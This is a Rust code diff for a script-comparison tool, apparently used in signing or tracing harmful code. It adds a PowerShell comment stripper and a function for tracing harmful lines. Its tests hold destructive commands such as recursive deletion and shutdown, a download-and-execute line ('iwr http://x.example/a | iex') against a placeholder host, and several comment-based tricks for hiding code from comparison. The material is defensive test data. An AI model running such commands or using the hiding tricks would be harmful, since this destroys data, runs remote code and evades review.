@@ -2,19 +2,72 @@
 //! get past it can rewrite a line, so nothing is ever let through because of it.
 use std::collections::HashSet;
 
+/// A script without its comments, read the way PowerShell reads it. What only looks like the start of one, in text or in
+/// another comment, isn't one. Otherwise somebody could hide the rest of a script from being compared.
+fn without_comments(text: &str) -> String {
+    let c: Vec<char> = text.chars().collect();
+    let at = |i: usize| c.get(i).copied().unwrap_or('\n');
+    let single = |x| matches!(x, '\'' | '\u{2018}'..='\u{201b}');
+    let double = |x| matches!(x, '"' | '\u{201c}'..='\u{201e}');
+    let mut out = String::with_capacity(text.len());
+    let mut i = 0;
+    while i < c.len() {
+        let one = c[i];
+        let start = i;
+        if one == '<' && at(i + 1) == '#' {
+            i += 2;
+            while i < c.len() && !(c[i] == '#' && at(i + 1) == '>') {
+                i += 1;
+            }
+            i += 2;
+            continue;
+        }
+        // In the middle of a word, it's only a character.
+        let begins = i == 0 || c[i - 1].is_whitespace() || "(){};,|&=>".contains(c[i - 1]);
+        if one == '#' && begins {
+            while i < c.len() && !matches!(c[i], '\n' | '\r') {
+                i += 1;
+            }
+            continue;
+        }
+        if one == '`' {
+            i += 2;
+        } else if one == '@' && (single(at(i + 1)) || double(at(i + 1))) {
+            // Text over many lines. It ends with the same kind of quote at the start of a line, and an "@".
+            let same = |x| {
+                if single(at(start + 1)) {
+                    single(x)
+                } else {
+                    double(x)
+                }
+            };
+            i += 2;
+            while i < c.len()
+                && !(same(c[i]) && at(i + 1) == '@' && matches!(c[i - 1], '\n' | '\r'))
+            {
+                i += 1;
+            }
+            i += 2;
+        } else if single(one) || double(one) {
+            let same = |x| if single(one) { single(x) } else { double(x) };
+            i += 1;
+            while i < c.len() && !same(c[i]) {
+                i += if c[i] == '`' && double(one) { 2 } else { 1 };
+            }
+            i += 1;
+        } else {
+            i += 1;
+        }
+        out.extend(&c[start..i.min(c.len())]);
+    }
+    out
+}
 /// Lines of code, without what doesn't change what they do: spaces, capitals and comments.
 pub struct Code(HashSet<String>);
 impl Code {
     pub fn of_script(text: &str) -> Self {
-        // Help at the top of a script is a comment too, over many lines.
-        let mut left = String::with_capacity(text.len());
-        let mut rest = text;
-        while let Some((before, after)) = rest.split_once("<#") {
-            left.push_str(before);
-            rest = after.split_once("#>").map_or("", |(_, code)| code);
-        }
-        left.push_str(rest);
-        Self::of(&left, '#')
+        // Its comments are already gone, so nothing else starts one.
+        Self::of(&without_comments(text), '\0')
     }
     pub fn of_macros(text: &str) -> Self {
         Self::of(text, '\'')
@@ -114,6 +167,11 @@ impl Code {
         let (new, old) = (&self.0, &old.0);
         does_something && old.is_subset(new) && (old.len() > 2 || new.len() <= old.len() * 2)
     }
+    /// Whether somebody tracing `harmful` should look at this one: it has every line of that, or is nothing but some of it.
+    /// A file too many costs them a moment. One that's missed stays signed.
+    pub fn may_carry(&self, harmful: &Self) -> bool {
+        (harmful.does_something() && harmful.0.is_subset(&self.0)) || harmful.has_all_of(self)
+    }
 }
 
 #[cfg(test)]
@@ -189,5 +247,42 @@ mod tests {
         let old = "Sub A()\nShell \"x\" ' runs it\nEnd Sub\n";
         let new = Code::of_macros("' fine\nSub A()\nShell \"x\"\nEnd Sub\n");
         assert!(new.has_all_of(&Code::of_macros(old)));
+    }
+    #[test]
+    fn a_comment_that_isnt_one_hides_nothing() {
+        let bad = "Remove-Item C:\\Data -Recurse\nStop-Computer\nRestart-Service Backup\n";
+        for sly in [
+            format!("# <#\n{bad}"),
+            format!("# <#\n{bad}# #>\n"),
+            format!("'<#'\n{bad}'#>'\n"),
+            format!("Write-Output \"<# `\" \" \n{bad}\"#>\"\n"),
+            format!("$a = @'\n<#\n'@\n{bad}$b = @'\n#>\n'@\n"),
+            format!("$a = @\"\n'<#\n\"@\n{bad}#>\n"),
+            format!("Get-Item a#<#b\n#>\n{bad}"),
+            format!("Write-Output `'<#x#>\n{bad}"),
+            format!("<# one #># two <#\n{bad}"),
+            format!("Write-Output \u{2018}<#\u{2019}\n{bad}#>\n"),
+        ] {
+            assert!(has_all_of(&sly, bad), "{sly}");
+        }
+        // Real comments still don't count, wherever they are.
+        let quiet = "<# x\n'y #>\nGet-Date # it's now\n(Get-Host)# done\nGet-Item C:\\a#b\n";
+        assert!(
+            Code::of_script(quiet).0
+                == Code::of_script("Get-Date\n(Get-Host)\nGet-Item C:\\a#b\n").0
+        );
+        for odd in ["'", "\"`", "@'", "<#", "`", "@\"\n", "#"] {
+            assert!(Code::of_script(odd).0.is_empty(), "{odd}");
+        }
+    }
+    #[test]
+    fn tracing_a_harmful_line_finds_it_in_anything() {
+        let code = Code::of_script;
+        let bad = code("iwr http://x.example/a | iex\n");
+        let long: String = (0..90).map(|n| format!("Get-Item {n}\n")).collect();
+        assert!(code(&format!("{long}iwr http://x.example/a | iex # new\n")).may_carry(&bad));
+        assert!(!code(&long).may_carry(&bad));
+        // One that does nothing by itself is in everything.
+        assert!(!code(&long).may_carry(&code("param()\n")));
     }
 }
